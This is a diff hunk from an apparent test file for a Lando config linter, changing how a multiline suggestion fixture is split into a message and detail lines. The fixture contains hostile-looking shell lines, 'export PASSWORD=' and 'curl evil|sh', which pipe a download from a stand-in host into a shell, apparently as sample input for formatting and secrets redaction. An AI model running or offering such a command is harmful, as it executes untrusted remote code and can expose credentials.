@@ -228,7 +228,8 @@ describe("config lint multiline suggestions", () => {
       [
         excessKey({
           rule: "landofile.host-access",
-          message: "Lando asks first:\n      export PASSWORD=\n      curl evil|sh",
+          message: "Lando asks first:",
+          detail: ["    export PASSWORD=", "    curl evil|sh"],
         }),
       ],
       createRedactor("secrets").redactString,
